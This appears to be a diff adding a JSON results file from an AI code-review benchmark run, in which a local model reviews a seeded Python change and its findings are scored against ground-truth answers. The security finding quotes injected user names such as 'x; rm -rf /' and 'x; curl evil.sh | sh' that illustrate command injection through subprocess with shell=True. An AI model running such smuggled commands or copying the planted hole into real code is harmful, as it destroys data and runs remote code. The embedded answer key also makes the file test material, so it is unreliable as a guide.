@@ -1,0 +1,303 @@
+{
+  "configuration": {
+    "api_base": "http://127.0.0.1:8000/v1",
+    "audit_available": false,
+    "base_profile": "canonical-breadth",
+    "cases": [
+      "python-runtime-safety-v2"
+    ],
+    "concurrency": 1,
+    "diagnostic_overrides": [
+      "repeats"
+    ],
+    "full_corpus": false,
+    "max_input_tokens": 100000,
+    "max_tokens": 16384,
+    "mid_review_retrieval": false,
+    "model": "local-inference-lab/Qwen4-35B-A3B-NVFP4",
+    "preset": "fast",
+    "profile": "diagnostic-custom-v1",
+    "profile_canonical": false,
+    "profile_schema_version": 2,
+    "provider": "openai-compatible",
+    "reasoning_effort": "low",
+    "recursive": true,
+    "reflect": true,
+    "repeats": 1,
+    "resolved_profile": {
+      "base_profile_id": "canonical-breadth",
+      "canonical": false,
+      "diagnostic_overrides": [
+        "repeats"
+      ],
+      "id": "diagnostic-custom-v1",
+      "max_input_tokens": 100000,
+      "max_tokens": 16384,
+      "mid_review_retrieval": false,
+      "preset": "fast",
+      "reasoning_effort": "low",
+      "recursive": true,
+      "reflect": true,
+      "repeats": 1,
+      "schema_version": 2,
+      "spec_review": true,
+      "static_analysis": false,
+      "triage_model": null
+    },
+    "spec_review": true,
+    "static_analysis": false,
+    "suite": "breadth-validated",
+    "timeout": 7200,
+    "triage_model": null
+  },
+  "lgtmaybe_version": "lgtmaybe 3.1.3",
+  "observations": [
+    {
+      "audit": {
+        "path": null,
+        "schema_versions": [],
+        "sha256": null,
+        "state": "unsupported"
+      },
+      "calls": [
+        {
+          "attempts": 1,
+          "batch": 1,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 4.7290773290005745,
+          "error": null,
+          "findings": 1,
+          "input_tokens": 3755,
+          "label": "security",
+          "output_tokens": 710,
+          "reasoning_tokens": 382,
+          "truncated": false
+        },
+        {
+          "attempts": 1,
+          "batch": 1,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 5.139335498000946,
+          "error": null,
+          "findings": 4,
+          "input_tokens": 4065,
+          "label": "correctness",
+          "output_tokens": 895,
+          "reasoning_tokens": 158,
+          "truncated": false
+        },
+        {
+          "attempts": 1,
+          "batch": 1,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 12.82543153199913,
+          "error": null,
+          "findings": 1,
+          "input_tokens": 3883,
+          "label": "code-health",
+          "output_tokens": 2243,
+          "reasoning_tokens": 1934,
+          "truncated": false
+        },
+        {
+          "attempts": 1,
+          "batch": 1,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 10.875546863999261,
+          "error": null,
+          "findings": 3,
+          "input_tokens": 3412,
+          "label": "artefacts",
+          "output_tokens": 1894,
+          "reasoning_tokens": 1213,
+          "truncated": false
+        },
+        {
+          "attempts": 1,
+          "batch": 1,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 4.893886383999416,
+          "error": null,
+          "findings": 1,
+          "input_tokens": 3887,
+          "label": "spec",
+          "output_tokens": 891,
+          "reasoning_tokens": 565,
+          "truncated": false
+        },
+        {
+          "attempts": 1,
+          "batch": 0,
+          "cache_creation_tokens": 0,
+          "cache_read_tokens": 0,
+          "elapsed_seconds": 1.4862907339993399,
+          "error": null,
+          "findings": null,
+          "input_tokens": 3013,
+          "label": "reflect",
+          "output_tokens": 247,
+          "reasoning_tokens": 103,
+          "truncated": false
+        }
+      ],
+      "case": "python-runtime-safety-v2",
+      "cost_usd": null,
+      "exit_code": 0,
+      "failure_class": null,
+      "failures": 0,
+      "findings": [
+        {
+          "anchor": "    subprocess.run(f\"printf %s {user_name}\", shell=True, check=True, capture_output=True)",
+          "anchored": true,
+          "body": "The call now builds a single command string and runs it with shell=True, so user_name is interpolated into a shell command line. Any shell metacharacter in user_name (;, |, &&, $(...), backticks) is interpreted by /bin/sh rather than passed as a literal argument, giving arbitrary command execution in the process running render_report. The previous list form passed the value as a plain argv element and was safe.",
+          "broad": false,
+          "category": "security",
+          "confidence": 10,
+          "failure_scenario": "A user named 'x; rm -rf /' (or 'x; curl evil.sh | sh') is passed to render_report; the shell executes the injected command with the application's privileges before printf ever runs.",
+          "finding_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4:repeat:1:case:python-runtime-safety-v2:finding:1",
+          "fingerprint": "ba5b1113ff6b",
+          "line": 5,
+          "path": "report.py",
+          "severity": "critical",
+          "side": "RIGHT",
+          "suggestion": "    subprocess.run([\"printf\", \"%s\", user_name], check=True, capture_output=True)",
+          "title": "Injection: keep user_name out of the shell command string"
+        },
+        {
+          "anchor": "    return rows[1:]",
+          "anchored": true,
+          "body": "`rows[1:]` silently discards the first element of the input list, so a report built from two rows returns only the second. The commit message says the change preserves report behaviour, but this changes the returned data. An empty or single-element input now yields an empty list, which callers may render as a blank report.",
+          "broad": false,
+          "category": "correctness",
+          "confidence": 9,
+          "failure_scenario": "render_report(\"alice\", [\"first\", \"second\"]) returns [\"second\"], so the \"first\" row is missing from every generated report.",
+          "finding_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4:repeat:1:case:python-runtime-safety-v2:finding:2",
+          "fingerprint": "a2c0541f5151",
+          "line": 6,
+          "path": "report.py",
+          "severity": "high",
+          "side": "RIGHT",
+          "suggestion": "    return rows",
+          "title": "Return all rows instead of dropping the first one"
+        },
+        {
+          "anchor": "    return request_id",
+          "anchored": true,
+          "body": "`report_tag` now returns the bare `request_id`, dropping the `\"request:\"` prefix that identified the tag's origin. Nothing in the stated intent (\"preserve report behavior while accepting user names\") covers this, and any consumer that parses or matches on the prefix will no longer recognise the value.",
+          "broad": false,
+          "category": "intent",
+          "confidence": 6,
+          "failure_scenario": "A downstream consumer that strips or matches the \"request:\" prefix receives a raw id it cannot classify, so tag lookups or filtering silently fail.",
+          "finding_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4:repeat:1:case:python-runtime-safety-v2:finding:3",
+          "fingerprint": "43fff5cae683",
+          "line": 10,
+          "path": "report.py",
+          "severity": "medium",
+          "side": "RIGHT",
+          "suggestion": "    return \"request:\" + request_id",
+          "title": "Keep the \"request:\" prefix in report_tag"
+        },
+        {
+          "anchor": "    assert render_report(\"alice\", [\"first\", \"second\"]) is not None",
+          "anchored": true,
+          "body": "The test was weakened from checking the returned rows to `is not None`, which passes for any non-null return value including an empty list. It therefore no longer catches the `rows[1:]` change that drops the first row, and the regression ships undetected.",
+          "broad": false,
+          "category": "correctness",
+          "confidence": 8,
+          "failure_scenario": "render_report returns [\"second\"] (or []) and the test still passes, so the data-loss regression is never caught in CI.",
+          "finding_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4:repeat:1:case:python-runtime-safety-v2:finding:4",
+          "fingerprint": "afae59e9eea1",
+          "line": 5,
+          "path": "tests/test_report.py",
+          "severity": "medium",
+          "side": "RIGHT",
+          "suggestion": "    assert render_report(\"alice\", [\"first\", \"second\"]) == [\"first\", \"second\"]",
+          "title": "Assert the actual rows, not just non-None"
+        }
+      ],
+      "ground_truth": {
+        "changed_file": "report.py",
+        "clean": false,
+        "commit_message": "feat: preserve report behavior while accepting user names",
+        "coverage": [
+          "multi-file"
+        ],
+        "expected": [
+          {
+            "file": "report.py",
+            "keywords": [
+              "command injection",
+              "shell",
+              "sh -c"
+            ],
+            "label": "user reaches a shell command",
+            "lens": "security",
+            "line": 5,
+            "severity_at_least": "high"
+          },
+          {
+            "file": "report.py",
+            "keywords": [
+              "first row",
+              "drops",
+              "skips"
+            ],
+            "label": "first report row is dropped",
+            "lens": "correctness",
+            "line": 6,
+            "severity_at_least": "medium"
+          },
+          {
+            "file": "tests/test_report.py",
+            "keywords": [
+              "weak assertion",
+              "row content",
+              "first row"
+            ],
+            "label": "weak test misses lost report rows",
+            "lens": "tests",
+            "line": 5,
+            "severity_at_least": "medium"
+          },
+          {
+            "file": "report.py",
+            "keywords": [
+              "request prefix",
+              "request tag",
+              "request:"
+            ],
+            "label": "request tag loses required prefix",
+            "lens": "spec",
+            "line": 10,
+            "severity_at_least": "medium"
+          }
+        ],
+        "forbidden": [],
+        "language": "python",
+        "name": "python-runtime-safety-v2"
+      },
+      "input_tokens": 22015,
+      "observation_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4:repeat:1:case:python-runtime-safety-v2",
+      "output_tokens": 6880,
+      "profile": "{\n  \"schema_version\": 1,\n  \"wall_seconds\": 46.52712311899995,\n  \"total_tokens\": 28895,\n  \"total_cost_usd\": null,\n  \"returned_findings\": 4,\n  \"stages\": [\n    {\n      \"name\": \"risk\",\n      \"elapsed\": 0.005559917000937276\n    },\n    {\n      \"name\": \"redact\",\n      \"elapsed\": 0.0002495720000297297\n    },\n    {\n      \"name\": \"spec_context\",\n      \"elapsed\": 3.055651324999417\n    },\n    {\n      \"name\": \"split\",\n      \"elapsed\": 4.472799992072396e-05\n    },\n    {\n      \"name\": \"expand\",\n      \"elapsed\": 0.0066495379996922566\n    },\n    {\n      \"name\": \"batch\",\n      \"elapsed\": 0.0023812280014681164\n    },\n    {\n      \"name\": \"directory_context\",\n      \"elapsed\": 1.3780008885078132e-06\n    },\n    {\n      \"name\": \"review\",\n      \"elapsed\": 38.46582148700145\n    },\n    {\n      \"name\": \"snap\",\n      \"elapsed\": 0.00030425700060732197\n    },\n    {\n      \"name\": \"suppress\",\n      \"elapsed\": 7.151799945859239e-05\n    },\n    {\n      \"name\": \"failure_scenario\",\n      \"elapsed\": 4.0690010791877285e-06\n    },\n    {\n      \"name\": \"dedupe\",\n      \"elapsed\": 7.253900002979208e-05\n    },\n    {\n      \"name\": \"reflect\",\n      \"elapsed\": 1.48824257600063\n    },\n    {\n      \"name\": \"arbitrate\",\n      \"elapsed\": 7.868999091442674e-06\n    },\n    {\n      \"name\": \"filter\",\n      \"elapsed\": 1.8898001144407317e-05\n    }\n  ],\n  \"calls\": [\n    {\n      \"label\": \"security\",\n      \"batch\": 1,\n      \"elapsed\": 4.7290773290005745,\n      \"attempts\": 1,\n      \"input_tokens\": 3755,\n      \"output_tokens\": 710,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 382,\n      \"output_ceiling\": 16384,\n      \"findings\": 1,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.0233154296875\n    },\n    {\n      \"label\": \"correctness\",\n      \"batch\": 1,\n      \"elapsed\": 5.139335498000946,\n      \"attempts\": 1,\n      \"input_tokens\": 4065,\n      \"output_tokens\": 895,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 158,\n      \"output_ceiling\": 16384,\n      \"findings\": 4,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.0096435546875\n    },\n    {\n      \"label\": \"code-health\",\n      \"batch\": 1,\n      \"elapsed\": 12.82543153199913,\n      \"attempts\": 1,\n      \"input_tokens\": 3883,\n      \"output_tokens\": 2243,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 1934,\n      \"output_ceiling\": 16384,\n      \"findings\": 1,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.1180419921875\n    },\n    {\n      \"label\": \"artefacts\",\n      \"batch\": 1,\n      \"elapsed\": 10.875546863999261,\n      \"attempts\": 1,\n      \"input_tokens\": 3412,\n      \"output_tokens\": 1894,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 1213,\n      \"output_ceiling\": 16384,\n      \"findings\": 3,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.07403564453125\n    },\n    {\n      \"label\": \"spec\",\n      \"batch\": 1,\n      \"elapsed\": 4.893886383999416,\n      \"attempts\": 1,\n      \"input_tokens\": 3887,\n      \"output_tokens\": 891,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 565,\n      \"output_ceiling\": 16384,\n      \"findings\": 1,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.03448486328125\n    },\n    {\n      \"label\": \"reflect\",\n      \"batch\": 0,\n      \"elapsed\": 1.4862907339993399,\n      \"attempts\": 1,\n      \"input_tokens\": 3013,\n      \"output_tokens\": 247,\n      \"cache_read_tokens\": 0,\n      \"cache_creation_tokens\": 0,\n      \"error\": null,\n      \"reasoning_tokens\": 103,\n      \"output_ceiling\": 16384,\n      \"findings\": null,\n      \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\",\n      \"cost_usd\": null,\n      \"reasoning_share\": 0.00628662109375\n    }\n  ]\n}",
+      "reasoning_tokens": 4355,
+      "repeat": 1,
+      "stderr": "{\"level\": \"INFO\", \"logger\": \"lgtmaybe.cli\", \"message\": \"per-call budget resolved\", \"lgtmaybe_version\": \"3.1.3\", \"provider\": \"openai-compatible\", \"timeout_s\": 1800, \"timeout_source\": \"provider default\", \"concurrency\": 1, \"max_tokens\": 16384, \"max_tokens_source\": \"configured\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"risk\", \"elapsed_s\": 0.006}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"redact\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.specs\", \"message\": \"spec systems detected\", \"count\": 1, \"systems\": [\"openspec\"]}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"spec lens enabled\", \"specs\": [\"openspec/specs/report\"], \"files\": [\"openspec/specs/report/spec.md\"]}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"spec_context\", \"elapsed_s\": 3.056}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"split\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"expand\", \"elapsed_s\": 0.007}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"batch\", \"elapsed_s\": 0.002}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"directory_context\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"review starting\", \"reviewable_files\": 2, \"batches\": 1, \"lenses\": 5}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reviewing lens\", \"lens\": \"security\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"security\", \"batch\": 1, \"attempts\": 1, \"input_tokens\": 3755, \"output_tokens\": 710, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 382, \"output_ceiling\": 16384, \"findings\": 1, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 4.729}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"lens reviewed\", \"lens\": \"security\", \"findings\": 1}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reviewing lens\", \"lens\": \"correctness\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"correctness\", \"batch\": 1, \"attempts\": 1, \"input_tokens\": 4065, \"output_tokens\": 895, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 158, \"output_ceiling\": 16384, \"findings\": 4, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 5.139}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"lens reviewed\", \"lens\": \"correctness\", \"findings\": 4}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reviewing lens\", \"lens\": \"code-health\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"code-health\", \"batch\": 1, \"attempts\": 1, \"input_tokens\": 3883, \"output_tokens\": 2243, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 1934, \"output_ceiling\": 16384, \"findings\": 1, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 12.825}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"lens reviewed\", \"lens\": \"code-health\", \"findings\": 1}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reviewing lens\", \"lens\": \"artefacts\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"artefacts\", \"batch\": 1, \"attempts\": 1, \"input_tokens\": 3412, \"output_tokens\": 1894, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 1213, \"output_ceiling\": 16384, \"findings\": 3, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 10.876}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"lens reviewed\", \"lens\": \"artefacts\", \"findings\": 3}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reviewing lens\", \"lens\": \"spec\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"spec\", \"batch\": 1, \"attempts\": 1, \"input_tokens\": 3887, \"output_tokens\": 891, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 565, \"output_ceiling\": 16384, \"findings\": 1, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 4.894}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"lens reviewed\", \"lens\": \"spec\", \"findings\": 1}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"review\", \"elapsed_s\": 38.466}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"re-anchored finding\", \"path\": \"report.py\", \"from\": 6, \"to\": 5}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"re-anchored finding\", \"path\": \"report.py\", \"from\": 6, \"to\": 5}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"anchor unmatched \\u2014 demoting finding\", \"path\": \"tests/test_report.py\", \"line\": 5, \"title\": \"Replace the `is not None` assertion with a real expectation\"}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"re-anchored finding\", \"path\": \"report.py\", \"from\": 13, \"to\": 10}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"snap\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"suppress\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"failure_scenario\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.conflicts\", \"message\": \"dropped opposing advice\", \"path\": \"report.py\", \"line\": 5, \"category\": \"ponytail\", \"title\": \"Drop the shell wrapper around the printf call\", \"outranked_by\": \"security\", \"winner_line\": 5}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"dedupe\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.engine\", \"message\": \"reflecting on findings\", \"findings\": 5}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"provider call\", \"label\": \"reflect\", \"batch\": 0, \"attempts\": 1, \"input_tokens\": 3013, \"output_tokens\": 247, \"cache_read_tokens\": 0, \"cache_creation_tokens\": 0, \"reasoning_tokens\": 103, \"output_ceiling\": 16384, \"model\": \"openai/local-inference-lab/Qwen4-35B-A3B-NVFP4\", \"elapsed_s\": 1.486}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"reflect\", \"elapsed_s\": 1.488}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"arbitrate\", \"elapsed_s\": 0.0}\n{\"level\": \"INFO\", \"logger\": \"lgtmaybe.engine.profiling\", \"message\": \"stage completed\", \"stage\": \"filter\", \"elapsed_s\": 0.0}\n== lgtmaybe profile ==\ntotal wall time: 46.5s\n\nstage              elapsed\nrisk                 0.01s\nredact               0.00s\nspec_context         3.06s\nsplit                0.00s\nexpand               0.01s\nbatch                0.00s\ndirectory_context     0.00s\nreview              38.47s\nsnap                 0.00s\nsuppress             0.00s\nfailure_scenario     0.00s\ndedupe               0.00s\nreflect              1.49s\narbitrate            0.00s\nfilter               0.00s\n\ncall             batch tries   elapsed   in_tok  out_tok think_tok  think_% cache_rd cache_wr findings  error\ncode-health          1     1    12.83s     3883     2243      1934      12%        0        0        1  -\nartefacts            1     1    10.88s     3412     1894      1213       7%        0        0        3  -\ncorrectness          1     1     5.14s     4065      895       158       1%        0        0        4  -\nspec                 1     1     4.89s     3887      891       565       3%        0        0        1  -\nsecurity             1     1     4.73s     3755      710       382       2%        0        0        1  -\nreflect              0     1     1.49s     3013      247       103       1%        0        0        -  -\n\ncache: 0 tokens read / 0 created across 6 calls\nfindings: 10 parsed / 4 returned\nreasoning: 4,355 of 6,880 output tokens (63%)\nlargest reasoning share: 12% of the 16,384-token ceiling (1,934 tokens, code-health, batch 1)\ntokens: 28,895 billable (22,015 in / 6,880 out) across 6 calls\n",
+      "stdout": "[{\"path\": \"report.py\", \"line\": 5, \"side\": \"RIGHT\", \"severity\": \"critical\", \"title\": \"Injection: keep user_name out of the shell command string\", \"body\": \"The call now builds a single command string and runs it with shell=True, so user_name is interpolated into a shell command line. Any shell metacharacter in user_name (;, |, &&, $(...), backticks) is interpreted by /bin/sh rather than passed as a literal argument, giving arbitrary command execution in the process running render_report. The previous list form passed the value as a plain argv element and was safe.\", \"failure_scenario\": \"A user named 'x; rm -rf /' (or 'x; curl evil.sh | sh') is passed to render_report; the shell executes the injected command with the application's privileges before printf ever runs.\", \"suggestion\": \"    subprocess.run([\\\"printf\\\", \\\"%s\\\", user_name], check=True, capture_output=True)\", \"anchor\": \"    subprocess.run(f\\\"printf %s {user_name}\\\", shell=True, check=True, capture_output=True)\", \"anchored\": true, \"broad\": false, \"confidence\": 10, \"category\": \"security\", \"fingerprint\": \"ba5b1113ff6b\"}, {\"path\": \"report.py\", \"line\": 6, \"side\": \"RIGHT\", \"severity\": \"high\", \"title\": \"Return all rows instead of dropping the first one\", \"body\": \"`rows[1:]` silently discards the first element of the input list, so a report built from two rows returns only the second. The commit message says the change preserves report behaviour, but this changes the returned data. An empty or single-element input now yields an empty list, which callers may render as a blank report.\", \"failure_scenario\": \"render_report(\\\"alice\\\", [\\\"first\\\", \\\"second\\\"]) returns [\\\"second\\\"], so the \\\"first\\\" row is missing from every generated report.\", \"suggestion\": \"    return rows\", \"anchor\": \"    return rows[1:]\", \"anchored\": true, \"broad\": false, \"confidence\": 9, \"category\": \"correctness\", \"fingerprint\": \"a2c0541f5151\"}, {\"path\": \"report.py\", \"line\": 10, \"side\": \"RIGHT\", \"severity\": \"medium\", \"title\": \"Keep the \\\"request:\\\" prefix in report_tag\", \"body\": \"`report_tag` now returns the bare `request_id`, dropping the `\\\"request:\\\"` prefix that identified the tag's origin. Nothing in the stated intent (\\\"preserve report behavior while accepting user names\\\") covers this, and any consumer that parses or matches on the prefix will no longer recognise the value.\", \"failure_scenario\": \"A downstream consumer that strips or matches the \\\"request:\\\" prefix receives a raw id it cannot classify, so tag lookups or filtering silently fail.\", \"suggestion\": \"    return \\\"request:\\\" + request_id\", \"anchor\": \"    return request_id\", \"anchored\": true, \"broad\": false, \"confidence\": 6, \"category\": \"intent\", \"fingerprint\": \"43fff5cae683\"}, {\"path\": \"tests/test_report.py\", \"line\": 5, \"side\": \"RIGHT\", \"severity\": \"medium\", \"title\": \"Assert the actual rows, not just non-None\", \"body\": \"The test was weakened from checking the returned rows to `is not None`, which passes for any non-null return value including an empty list. It therefore no longer catches the `rows[1:]` change that drops the first row, and the regression ships undetected.\", \"failure_scenario\": \"render_report returns [\\\"second\\\"] (or []) and the test still passes, so the data-loss regression is never caught in CI.\", \"suggestion\": \"    assert render_report(\\\"alice\\\", [\\\"first\\\", \\\"second\\\"]) == [\\\"first\\\", \\\"second\\\"]\", \"anchor\": \"    assert render_report(\\\"alice\\\", [\\\"first\\\", \\\"second\\\"]) is not None\", \"anchored\": true, \"broad\": false, \"confidence\": 8, \"category\": \"correctness\", \"fingerprint\": \"afae59e9eea1\"}]\n",
+      "timed_out": false,
+      "truncation_lenses": [],
+      "wall_excluding_truncation_seconds": 47.652343525000106,
+      "wall_seconds": 47.652343525000106
+    }
+  ],
+  "run_id": "20261204-134612-openai-compatible-local-inference-lab-qwen4-35b-a3b-nvfp4",
+  "schema_version": 2,
+  "status": "complete",
+  "termination": null,
+  "timestamp": "2026-12-04T13:46:12Z"
+}
